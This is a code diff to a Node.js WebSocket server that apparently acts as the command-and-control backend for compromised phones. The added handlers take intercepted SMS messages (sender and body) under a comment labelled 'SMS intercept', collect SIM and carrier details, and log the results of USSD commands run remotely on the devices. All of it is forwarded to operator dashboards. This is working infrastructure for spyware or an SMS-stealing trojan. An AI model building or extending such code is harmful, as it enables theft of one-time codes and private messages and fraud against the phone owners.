@@ -40,9 +40,56 @@ wss.on('connection', (ws, req) => {
     broadcastToDashboards({ type: 'DEVICE_STATUS', device: deviceAuth, status: 'CONNECTED' });
 
     ws.on('message', (message) => {
-        console.log(`[!] Message from ${deviceAuth}:`, message.toString());
-        // Forward message to the UI
-        broadcastToDashboards({ type: 'DEVICE_MSG', device: deviceAuth, payload: message.toString() });
+        const raw = message.toString();
+        let parsed;
+
+        try { parsed = JSON.parse(raw); } catch(e) {
+            console.log(`[RAW] ${deviceAuth}: ${raw}`);
+            return;
+        }
+
+        // ── SMS intercept ─────────────────────────────────
+        if (parsed.type === 'DEVICE_SMS') {
+            parsed.device = deviceAuth;
+            console.log(`[📬 SMS] Device=${deviceAuth} From=${parsed.sender}: ${parsed.body}`);
+            broadcastToDashboards(parsed);
+            return;
+        }
+
+        // ── SIM info ──────────────────────────────────────
+        if (parsed.type === 'DEVICE_INFO') {
+            const simStr = (parsed.sims || []).map(s => `SIM${s.slot}:${s.carrier}`).join(', ');
+            console.log(`[SIM] Device=${deviceAuth}: ${simStr}`);
+            broadcastToDashboards({ type: 'DEVICE_SIMS', device: deviceAuth, sims: parsed.sims });
+            return;
+        }
+
+        // ── USSD Result (execution_id + status + response) ─
+        if (parsed.execution_id && parsed.status) {
+            const icons = { success:'✅', success_forced:'✅', info:'ℹ️', warning:'⚠️', timeout:'⏱', failed:'❌', error:'❌' };
+            const icon = icons[parsed.status] || '?';
+            if (parsed.status === 'success' || parsed.status === 'success_forced') {
+                console.log(`[${icon} USSD OK] Device=${deviceAuth} ID=${parsed.execution_id}\n  Response: ${parsed.response}`);
+            } else if (parsed.status === 'info') {
+                console.log(`[${icon} INFO] Device=${deviceAuth} ID=${parsed.execution_id}: ${parsed.response}`);
+            } else if (parsed.status === 'warning') {
+                console.warn(`[${icon} WARN] Device=${deviceAuth}: ${parsed.response}`);
+            } else {
+                console.error(`[${icon} ${parsed.status.toUpperCase()}] Device=${deviceAuth} ID=${parsed.execution_id}: ${parsed.response}`);
+            }
+            broadcastToDashboards({
+                type: 'USSD_RESULT',
+                device: deviceAuth,
+                execution_id: parsed.execution_id,
+                status: parsed.status,
+                response: parsed.response
+            });
+            return;
+        }
+
+        // ── Unknown ───────────────────────────────────────
+        console.log(`[?] ${deviceAuth}:`, parsed);
+        broadcastToDashboards({ type: 'DEVICE_MSG', device: deviceAuth, payload: raw });
     });
 
     ws.on('close', () => {
